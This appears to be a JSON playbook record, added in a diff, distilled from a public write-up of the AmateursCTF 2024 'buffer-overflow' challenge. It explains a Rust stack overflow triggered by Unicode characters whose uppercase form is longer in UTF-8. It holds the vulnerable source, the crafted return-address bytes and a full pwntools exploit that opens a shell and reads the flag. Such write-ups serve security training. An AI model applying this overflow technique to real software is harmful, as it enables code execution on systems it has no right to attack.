@@ -1,0 +1,196 @@
+{
+  "id": "r3b0rnsh4d0ws-ctf-archive-5bc5316511d6",
+  "technique_id": "TECH-7FB419E58D935A44",
+  "name": "AmateursCTF 2024 — buffer-overflow",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "mitigations",
+  "platform": "CTF Archive",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "https"
+  ],
+  "technologies": [
+    "Python",
+    "Rust"
+  ],
+  "description": "Rust uppercase() in libchal.so copies the *uppercased* string length (bytes.len()) into a fixed 0x1020-byte stack buffer with no destination-size check. Picking a Unicode char whose uppercase form is *longer in UTF-8* (U+0240 ɀ 2B → U+2C7F Ɀ 3B, +1 byte/char) lets us stretch the output past the saved RIP. The ret address bytes must be invariant under to_uppercase; we craft the tail so it lands on win+1 (0x4012a1), whose mov rbp,rsp repairs the clobbered stack pointer so system(\"/bin/sh\") runs.",
+  "concept": "Rust uppercase() in libchal.so copies the *uppercased* string length (bytes.len()) into a fixed 0x1020-byte stack buffer with no destination-size check. Picking a Unicode char whose uppercase form is *longer in UTF-8* (U+0240 ɀ 2B → U+2C7F Ɀ 3B, +1 byte/char) lets us stretch the output past the saved RIP. The ret address bytes must be invariant under to_uppercase; we craft the tail so it lands on win+1 (0x4012a1), whose mov rbp,rsp repairs the clobbered stack pointer so system(\"/bin/sh\") runs.",
+  "objective": "Reproduce the documented solution for AmateursCTF 2024 — buffer-overflow and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Source (chal.rs)",
+    "Crafting the return address",
+    "Exploit"
+  ],
+  "flag_method": {
+    "method": "The write-up states: flag is `<REDACTED_FLAG>` style — local uses fake_flag)",
+    "location": "solution text",
+    "format": "PREFIX{...}"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "r3b0rnsh4d0ws/ctf-archive",
+    "url": "https://github.com/r3b0rnsh4d0ws/ctf-archive/blob/554b7511a5aaaa12143fbda0dd6c65a093ca81ad/writeups/AmateursCTF-2024/Pwn/amateursctf_2024_buffer_overflow.md",
+    "author": "r3b0rnsh4d0ws",
+    "license": "not stated",
+    "path": "writeups/AmateursCTF-2024/Pwn/amateursctf_2024_buffer_overflow.md",
+    "commit": "554b7511a5aaaa12143fbda0dd6c65a093ca81ad",
+    "retrieved_at": "2026-11-25T16:42:11.008612+00:00",
+    "content_sha256": "735c32d9c7a9496976891d7698f06fae67909f2c8ddbc3cdc6b35fa9e5290100",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "f59367a3d920cb6a496c73c1a5435176490f35c7bf8680d01964b8cbf985fa90",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 1,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/r3b0rnsh4d0ws/ctf-archive/blob/554b7511a5aaaa12143fbda0dd6c65a093ca81ad/writeups/AmateursCTF-2024/Pwn/amateursctf_2024_buffer_overflow.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/r3b0rnsh4d0ws/ctf-archive/blob/554b7511a5aaaa12143fbda0dd6c65a093ca81ad/writeups/AmateursCTF-2024/Pwn/amateursctf_2024_buffer_overflow.md"
+  ],
+  "source_repository": "r3b0rnsh4d0ws/ctf-archive",
+  "author": "r3b0rnsh4d0ws",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-25T16:42:11.008659+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "AmateursCTF 2024 — buffer-overflow",
+      "mitigations",
+      "CTF Archive"
+    ],
+    "services": [
+      "https"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "source-chal-rs",
+      "phase": "exploitation",
+      "title": "Source (chal.rs)",
+      "action": "Perform the documented Source (chal.rs) step.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#[no_mangle]\npub extern \"C\" fn uppercase(src: *const u8, srclen: usize, dst: *mut u8) {\n    unsafe {\n        let upper = ManuallyDrop::new(\n            str::from_utf8(slice::from_raw_parts(src, srclen)).unwrap().to_uppercase());\n        let bytes = upper.as_bytes();\n        let bytes_ptr = bytes.as_ptr();\n        ptr::copy_nonoverlapping(bytes_ptr, dst, bytes.len());  // <-- overflow\n    }\n}",
+      "language": "rust",
+      "tool": "",
+      "expected": "",
+      "next_step": "Crafting the return address",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "crafting-the-return-address",
+      "phase": "analysis",
+      "title": "Crafting the return address",
+      "action": "Only bytes *invariant* under to_uppercase can pass through (digits, @, control bytes like \\x12, multi-byte chars like ¡, NULs — all valid UTF-8). Payload: '\\xc2\\xa1' = U+00A1 ¡, invariant (2B), \\x12 (1B), '@' (1B), \\x00×5 Output offset 0x1028..0x1030 = A1 12 40 00 00 00 00 00 = 0x4012A1 = win+1",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "'\\xc9\\x80'*0x562  +  'a'  +  '\\xc2\\xa1\\x12\\x40\\x00\\x00\\x00\\x00\\x00'",
+      "next_step": "Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit",
+      "phase": "exploitation",
+      "title": "Exploit",
+      "action": "Perform the documented Exploit step.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\nimport time\nexe = ELF('./chal')\nld, libdir = './lib/ld-linux-x86-64.so.2', './lib'\nio = process([ld, '--library-path', libdir, exe.path])\npayload = b'\\xc9\\x80' * 0x562 + b'a' + b'\\xc2\\xa1\\x12\\x40\\x00\\x00\\x00\\x00\\x00'\nio.sendline(payload)              # overflow -> land at win+1\ntime.sleep(0.5)                   # let read() finish so shell cmds stay in pipe\nio.sendline(b'cat flag.txt; exit')\nprint(io.recvall(timeout=3))",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "source-chal-rs",
+      "phase": "exploitation",
+      "title": "Source (chal.rs)",
+      "action": "Perform the documented Source (chal.rs) step.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#[no_mangle]\npub extern \"C\" fn uppercase(src: *const u8, srclen: usize, dst: *mut u8) {\n    unsafe {\n        let upper = ManuallyDrop::new(\n            str::from_utf8(slice::from_raw_parts(src, srclen)).unwrap().to_uppercase());\n        let bytes = upper.as_bytes();\n        let bytes_ptr = bytes.as_ptr();\n        ptr::copy_nonoverlapping(bytes_ptr, dst, bytes.len());  // <-- overflow\n    }\n}",
+      "language": "rust",
+      "tool": "",
+      "expected": "",
+      "next_step": "Crafting the return address",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "crafting-the-return-address",
+      "phase": "analysis",
+      "title": "Crafting the return address",
+      "action": "Only bytes *invariant* under to_uppercase can pass through (digits, @, control bytes like \\x12, multi-byte chars like ¡, NULs — all valid UTF-8). Payload: '\\xc2\\xa1' = U+00A1 ¡, invariant (2B), \\x12 (1B), '@' (1B), \\x00×5 Output offset 0x1028..0x1030 = A1 12 40 00 00 00 00 00 = 0x4012A1 = win+1",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "'\\xc9\\x80'*0x562  +  'a'  +  '\\xc2\\xa1\\x12\\x40\\x00\\x00\\x00\\x00\\x00'",
+      "next_step": "Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit",
+      "phase": "exploitation",
+      "title": "Exploit",
+      "action": "Perform the documented Exploit step.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\nimport time\nexe = ELF('./chal')\nld, libdir = './lib/ld-linux-x86-64.so.2', './lib'\nio = process([ld, '--library-path', libdir, exe.path])\npayload = b'\\xc9\\x80' * 0x562 + b'a' + b'\\xc2\\xa1\\x12\\x40\\x00\\x00\\x00\\x00\\x00'\nio.sendline(payload)              # overflow -> land at win+1\ntime.sleep(0.5)                   # let read() finish so shell cmds stay in pipe\nio.sendline(b'cat flag.txt; exit')\nprint(io.recvall(timeout=3))",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools",
+    "checksec"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-25T16:42:11.193471+00:00",
+  "updated_at": "2026-11-26T14:18:29.763667+00:00"
+}
